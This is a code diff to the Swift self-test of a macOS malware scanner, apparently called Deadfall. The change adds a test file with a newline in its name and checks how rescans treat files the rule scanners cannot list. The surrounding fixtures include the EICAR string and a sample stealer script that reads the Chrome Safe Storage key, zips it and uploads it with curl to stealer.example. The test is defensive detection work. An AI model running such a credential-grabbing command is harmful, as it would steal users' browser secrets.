@@ -515,6 +515,9 @@ enum SelfTest {
         try? Data([0xCF, 0xFA, 0xED, 0xFE] + Array("deadfall-selftest-\(UUID())".utf8)).write(to: known)
         chmod(known.path, 0o755)
         try? Data(#"X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"#.utf8).write(to: eicar)
+        // A name with a newline can't go on the rule scanners' list, so it's never marked as checked by them.
+        let oddName = dir.appending(path: "odd\nname.sh")
+        try? Data("#!/bin/sh\necho deadfall-selftest-newline-\(UUID())\n".utf8).write(to: oddName)
         if let h = sha256(of: known) { Store.shared.addHashes([(h, "SelfTest.Known")], source: "SelfTest") }
         defer { Store.shared.deleteHashes(source: "SelfTest"); Store.shared.forgetTree(dir.path) }
 
@@ -536,8 +539,11 @@ enum SelfTest {
         check(byFile["eicar.com"]?.isEmpty == false, "EICAR test file detected")
         check(byFile["hello.sh"] == nil, "clean script not flagged")
         let ruleHits = Set(first.filter { $0.engine.contains("Deadfall") || $0.engine.contains("YARA") || $0.engine.contains("XProtect") }.map(\.path)).count
-        check(second.hashed == 0 && second.scanned == ruleHits,
-              "rescan re-reads only flagged files (hashed \(second.hashed), scanned \(second.scanned) of \(ruleHits) flagged)")
+        let ruleVersion = ThreatDB.compiledRules()?.version ?? 0
+        let oddCleared = sha256(of: oddName).flatMap { Data(hex: $0) }.map { Store.shared.clearedHashes(rules: ruleVersion).contains($0) }
+        check(ruleVersion == 0 || oddCleared == false, "a file whose name the rule scanners' list can't hold isn't marked as checked by them")
+        check(second.hashed == 0 && second.scanned == ruleHits + (ruleVersion == 0 ? 0 : 1),
+              "rescan re-reads only flagged files and what the rules couldn't read (hashed \(second.hashed), scanned \(second.scanned) of \(ruleHits) flagged)")
         check(second.remembered >= 3, "rescan remembers every file")
         check(vt?.flagged == 3 && vt?.verdicts.first?.result == "Trojan.Test", "VirusTotal answer served from cache, no API call")
         check(Engine.classify("photo.jpg", size: 10, mode: 0o644, inLaunchFolder: false) == .no, "images are not inspected")
@@ -1696,7 +1702,7 @@ enum SelfTest {
                 .write(to: reader, atomically: true, encoding: .utf8)
             try? "k=$(security find-generic-password -wa 'Chrome Safe Storage')\necho \"$k\" > /tmp/k; zip -r /tmp/l.zip /tmp/k\ncurl -s -F f=@/tmp/l.zip http://stealer.example/u\n"
                 .write(to: grabber, atomically: true, encoding: .utf8)
-            let keyHits = Engine.yaraScan([reader.path, grabber.path], rules: rules, cancel: Engine.Cancel()).filter { $0.name.hasSuffix("BrowserKeyRequest") }.map(\.fileName)
+            let keyHits = Engine.yaraScan([reader.path, grabber.path], rules: rules, cancel: Engine.Cancel()).found.filter { $0.name.hasSuffix("BrowserKeyRequest") }.map(\.fileName)
             check(keyHits == ["grab.sh"], "asking for a browser key is a stealer only with an upload or an archive (\(keyHits))")
         }
 
